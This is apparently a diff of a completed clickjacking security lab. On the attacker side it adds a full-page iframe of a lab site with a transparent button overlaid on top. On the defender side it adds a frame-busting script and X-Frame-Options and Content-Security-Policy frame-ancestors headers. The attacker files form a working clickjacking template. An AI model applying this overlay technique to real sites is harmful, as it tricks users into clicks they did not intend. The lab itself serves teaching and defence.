@@ -1,0 +1,98 @@
+diff -ruN -x .git /home/seed/backups-sprint4/lab-cj-pristine/attacker/attacker.css /home/seed/lab-cj/attacker/attacker.css
+--- /home/seed/backups-sprint4/lab-cj-pristine/attacker/attacker.css	2021-02-06 09:59:39.000000000 -0500
++++ /home/seed/lab-cj/attacker/attacker.css	2026-12-06 17:44:19.212069462 -0500
+@@ -1,13 +1,22 @@
+ 
+ 
+ iframe {
+-    /* TODO: add iframe css here (Task 1) */
++    position: absolute;
++    top: 0;
++    left: 0;
++    width: 100%;
++    height: 100%;
++    border: none;
++    z-index: 1;
+ 
+ }
+ 
+ button{
+     /* Given button code for size and shape. You do not need to edit this. */
+     position: absolute;
++    z-index: 2;
++    top: 364px;
++    left: 48px;
+     border: none;
+     color: white;
+     padding: 35px 35px;
+@@ -20,7 +29,7 @@
+     /* TODO: edit/add attributes below for the malicious button (Task 2) */
+     /* You will want to change the button's position on the page and 
+        make the button transparent */
+-    color: white;  /* font color */
+-    background-color: blue;  /* button's background color */
++    color: transparent;  /* font color */
++    background-color: transparent;  /* button's background color */
+ 
+   }
+diff -ruN -x .git /home/seed/backups-sprint4/lab-cj-pristine/attacker/attacker.html /home/seed/lab-cj/attacker/attacker.html
+--- /home/seed/backups-sprint4/lab-cj-pristine/attacker/attacker.html	2021-02-06 09:59:39.000000000 -0500
++++ /home/seed/lab-cj/attacker/attacker.html	2026-12-06 17:53:02.479526038 -0500
+@@ -3,12 +3,11 @@
+     <head>
+         <title>Attacker</title>
+         <meta charset="utf-8"/>
+-        <link rel="stylesheet" href="https://stackpath.bootstrapcdn.com/bootstrap/4.4.1/css/bootstrap.min.css" integrity="sha384-Vkoo8x4CGsO3+Hhxv8T/Q5PaXtkKtu6ug5TOeNV6gBiFeWPGFN9MuhOf23Q9Ifjh" crossorigin="anonymous">
+         <link href="attacker.css" type="text/css" rel="stylesheet"/>
+     </head>
+     
+     <body>
+-        <!-- TODO: place your iframe HERE (Task 1) -->
++        <iframe src="http://www.cjlab.com" frameborder="0" sandbox></iframe>
+         
+         <!-- The malicious button's html code has already been provided for you. 
+             Note that the button code must come after iframe code-->
+diff -ruN -x .git /home/seed/backups-sprint4/lab-cj-pristine/defender/index.html /home/seed/lab-cj/defender/index.html
+--- /home/seed/backups-sprint4/lab-cj-pristine/defender/index.html	2021-02-06 09:59:39.000000000 -0500
++++ /home/seed/lab-cj/defender/index.html	2026-12-06 18:12:44.280204399 -0500
+@@ -3,7 +3,6 @@
+     <head>
+         <title>Alice's Cupcakes</title>
+         <meta charset="utf-8"/>
+-        <link href="https://fonts.googleapis.com/css?family=Montserrat:800|Raleway:300" rel="stylesheet">
+         <link href="defender.css" type="text/css" rel="stylesheet"/>
+     </head>
+ 
+@@ -48,10 +47,10 @@
+         };
+ 
+         function makeThisFrameOnTop() {
+-            // TODO: write a frame-busting function according to
+-            // instructions (Task 3)
+-
+-	}
++            if (window.top !== window.self) {
++                window.top.location.href = window.self.location.href;
++            }
++        }
+ 
+     </script>
+ 
+diff -ruN -x .git /home/seed/backups-sprint4/lab-cj-pristine/image_defender/apache_defender.conf /home/seed/lab-cj/image_defender/apache_defender.conf
+--- /home/seed/backups-sprint4/lab-cj-pristine/image_defender/apache_defender.conf	2021-02-06 09:59:39.000000000 -0500
++++ /home/seed/lab-cj/image_defender/apache_defender.conf	2026-12-06 18:44:20.596537129 -0500
+@@ -1,8 +1,6 @@
+-<VirtualHost *:80>
+-    DocumentRoot /var/www/defender
+-    ServerName www.cjlab.com
+-#    Header set <Header-name> "<value>";
+-#    Header set Content-Security-Policy " \
+-#             <directive> '<value>'; \
+-#           "
+-</VirtualHost>
++<VirtualHost *:80>
++    DocumentRoot /var/www/defender
++    ServerName www.cjlab.com
++    Header set X-Frame-Options "DENY"
++    Header set Content-Security-Policy "frame-ancestors 'none'"
++</VirtualHost>
